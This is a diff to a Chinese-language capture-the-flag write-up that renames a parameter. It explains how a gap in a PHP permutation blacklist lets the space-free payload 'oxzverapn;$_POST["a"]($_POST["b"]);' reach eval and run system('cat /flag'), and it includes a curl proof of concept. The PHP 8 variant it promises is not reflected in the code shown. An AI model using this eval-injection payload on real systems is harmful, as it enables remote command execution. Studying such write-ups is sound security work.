@@ -33,13 +33,13 @@ kb_aliases:
 
 ## 一句话结论
 
-题目用 `checkRequiredChars($WuCup, ['p','e','v','a','n','x','r','o','z'])` 校验输入「包含这些字符」，再用 `prohibited.txt` 做子串黑名单；但黑名单只枚举了这 9 个字母的**排列**而漏掉一个顺序，且没了空格检查之后，`oxzverapn;$_POST["a"]($_POST["b"]);` 既满足字符集又不在黑名单里，`eval` 后就是 `$_POST['a']($_POST['b'])` 任意函数调用。
+题目用 `checkRequiredChars($input, ['p','e','v','a','n','x','r','o','z'])` 校验输入「包含这些字符」，再用 `prohibited.txt` 做子串黑名单；但黑名单只枚举了这 9 个字母的**排列**而漏掉一个顺序，且没了空格检查之后，`oxzverapn;$_POST["a"]($_POST["b"]);` 既满足字符集又不在黑名单里，`eval` 后就是 `$_POST['a']($_POST['b'])` 任意函数调用。
 
 ## 原理
 
 - `checkRequiredChars` 只判断「是否包含每个必需字符」，不限制长度、顺序与其它字符，等价于「必须出现这 9 个字母」的弱约束。
 - `prohibited.txt` 是子串黑名单：把危险函数名（`system`、`passthru`…）的字母重排后逐行 `stripos` 比对。黑名单枚举了 `p,e,v,a,n,x,r,o,z` 的大部分排列，却漏掉 `oxzverapn` 这一种，于是这串本身不含任何黑名单子串，还能当合法 PHP 标识符拼接。
-- 关键细节：黑名单循环里有一行 `if ($line === '' && strpos($WuCup, ' ') === false) continue;` —— 只有「空行且输入无空格」才跳过；一旦 payload 含空格，空行不再跳过，但 `stripos($WuCup, '')` 对空串恒为 0（`!== false` 成立）会直接 die，所以 payload 必须**不含空格**，用 `;` 分隔语句、用 POST 参数传命令，从而完全避开空格。
+- 关键细节：黑名单循环里有一行 `if ($line === '' && strpos($input, ' ') === false) continue;` —— 只有「空行且输入无空格」才跳过；一旦 payload 含空格，空行不再跳过，但 `stripos($input, '')` 对空串恒为 0（`!== false` 成立）会直接 die，所以 payload 必须**不含空格**，用 `;` 分隔语句、用 POST 参数传命令，从而完全避开空格。
 - 最终 `eval('oxzverapn;$_POST["a"]($_POST["b"]);')`：`oxzverapn` 是未定义常量（PHP 8 会抛 Error，PHP 7 及以下当字符串 `"oxzverapn"` 并告警但不中断），随后执行变量函数 `$_POST['a']($_POST['b'])`，即 `system('cat /flag')`。
 
 ## 触发条件
@@ -52,7 +52,7 @@ kb_aliases:
 
 1. 访问被禁字符串清单（本例 `prohibited.txt` 可直读），统计它枚举了哪些字母排列、缺哪一种。
 2. 用缺失的排列作为开头标识符，`;` 后接 `$_POST['a']($_POST['b'])`，全程不带空格。
-3. POST 提交：`incompetent=HelloHacker&WuCup=oxzverapn;$_POST["a"]($_POST["b"]);&a=system&b=cat /flag`。
+3. POST 提交：`incompetent=HelloHacker&input=oxzverapn;$_POST["a"]($_POST["b"]);&a=system&b=cat /flag`。
 4. `eval` 执行变量函数，命令回显在响应里。
 
 ## PoC
@@ -60,14 +60,14 @@ kb_aliases:
 ```bash
 # 无空格、满足 9 个必需字符、不在黑名单中
 curl -s http://target/ -d 'incompetent=HelloHacker' \
-     --data-urlencode 'WuCup=oxzverapn;$_POST["a"]($_POST["b"]);' \
+     --data-urlencode 'input=oxzverapn;$_POST["a"]($_POST["b"]);' \
      --data-urlencode 'a=system' --data-urlencode 'b=cat /flag'
 ```
 
 PHP 8 下把开头换成不报错的等价写法（如 `0;` 会缺字符，因此仍用该排列，但改为 `("oxzverapn"=="x");`）：
 
 ```text
-WuCup=oxzverapn;$_POST["a"]($_POST["b"]);
+input=oxzverapn;$_POST["a"]($_POST["b"]);
 ```
 
 ## 变体与关联
